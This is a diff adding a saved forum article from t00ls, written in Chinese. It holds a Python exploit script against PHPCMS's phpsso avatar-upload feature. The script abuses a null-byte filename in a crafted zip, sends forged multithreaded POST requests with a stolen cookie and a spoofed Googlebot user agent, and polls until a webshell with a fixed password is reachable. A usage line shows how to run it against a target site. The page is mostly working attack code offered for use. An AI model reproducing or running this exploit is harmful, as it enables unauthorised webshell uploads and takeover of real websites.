+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;self.num = 1<br>
+<br>
+&nbsp; &nbsp; def _get(self,tmpfile):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;response = urllib2.urlopen(tmpfile)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if response.getcode() == 200:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print '\nSuccess!\nShell: %s\nPass is [1@3].' % self.shell<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;except urllib2.HTTPError,e:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;pass<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; def send_socket(self,host,headers):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if 'http://' in host:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;host = host.split('/')[2]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.connect((host, 80))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send(headers)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+<br>
+class ThreadStop(threading.Thread):<br>
+&nbsp; &nbsp; def run(self):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;try:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;chr = msvcrt.getch()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if chr == 'q':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print "stopped by your action( q )."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;except:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;os._exit(1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+def usage():<br>
+&nbsp; &nbsp; print '\n\tUsage: upload.py &lt;url&gt;&nbsp; &nbsp;&nbsp; &nbsp;'<br>
+&nbsp; &nbsp; print '\n\tExp: upload.py [url]www.vulns.org[/url]'<br>
+&nbsp; &nbsp; os._exit(0)<br>
+<br>
+def hex_to_asc(ch):<br>
+&nbsp; &nbsp; ch = int(float.fromhex(ch))<br>
+&nbsp; &nbsp; return '{:c}'.format(ch)<br>
+<br>
+def post_data():<br>
+&nbsp; &nbsp; postdata = ''<br>
+&nbsp; &nbsp; asc = hex_to_asc('00')<br>
+&nbsp; &nbsp; repstr = 'php%sphp' % asc<br>
+&nbsp; &nbsp; fps = open('phpcms.zip','rb')<br>
+&nbsp; &nbsp; for sbin in fps.readlines():<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;postdata += sbin<br>
+&nbsp; &nbsp; postdata = postdata.replace('php.php',repstr)<br>
+&nbsp; &nbsp; return postdata<br>
+<br>
+def exploit():<br>
+&nbsp; &nbsp; num&nbsp; &nbsp;&nbsp;&nbsp;= 1<br>
+&nbsp; &nbsp; loop&nbsp; &nbsp; = 1<br>
+&nbsp; &nbsp; threads = []<br>
+&nbsp; &nbsp; host&nbsp; &nbsp;= sys.argv[1]<br>
+&nbsp; &nbsp; cookie = sys.argv[2]<br>
+&nbsp; &nbsp; if 'http://' not in host:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;host = 'http://%s' % host<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; postdata = post_data()<br>
+&nbsp; &nbsp; mhost = host.split('/')[2]<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; dvalue&nbsp;&nbsp;= '3f84AABWUlIDVAFSUwRTVA9QVwRRUAFXAFcLUFNMWgYKAENAQzkDF0cMbgkGTlsAXQdlJQIJCEVqAE5mMUhUJ28FJHV8ABcgXCN5NS5ZNQ'<br>
+&nbsp; &nbsp; params&nbsp;&nbsp;= 'm=phpsso&amp;c=index&amp;a=uploadavatar&amp;auth_data=v=1&amp;appid=1&amp;data=%s' % dvalue<br>
+&nbsp; &nbsp; posturl = '%s?%s' % (postu,params)<br>
+&nbsp; &nbsp; header&nbsp;&nbsp;= 'POST %s HTTP/1.1\r\n' % posturl<br>
+&nbsp; &nbsp; header += 'Host: %s\r\n' % mhost<br>
+&nbsp; &nbsp; header += 'User-Agent: Googlebot/2.1 (+[url]http://www.google.com/bot.html[/url])\r\n'<br>
+&nbsp; &nbsp; header += 'Content-Type: application/octet-stream\r\n'<br>
+&nbsp; &nbsp; header += 'Accept-Encoding: gzip,deflate,sdch\r\n'<br>
+&nbsp; &nbsp; header += 'Content-Length: %d\r\n' % len(postdata)<br>
+&nbsp; &nbsp; header += 'Cookie: %s\r\n\r\n%s\r\n' % (cookie,postdata)<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; shouhu = ThreadStop()<br>
+&nbsp; &nbsp; shouhu.setDaemon(True)<br>
+&nbsp; &nbsp; shouhu.start()<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; for i in range(10):#线程数不能小了<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t = upload(num,loop,host,header,tmpfile,shell)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t.start()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;threads.append(t)<br>
+&nbsp; &nbsp; for th in threads:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;t.join()<br>
+<br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; if len(sys.argv) &lt; 2:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;usage()<br>
+&nbsp; &nbsp; else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exploit()</code></pre></div><strong>#7 Exp跑起来</strong><div id="code11"><pre><code>phpcms_exp.py www.vulns.org cookie值</code></pre></div>效果如下所示<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404251756c4e66338f4da8bbc.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404251756c4e66338f4da8bbc.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404251756632d22a7d8681d8c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404251756632d22a7d8681d8c.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
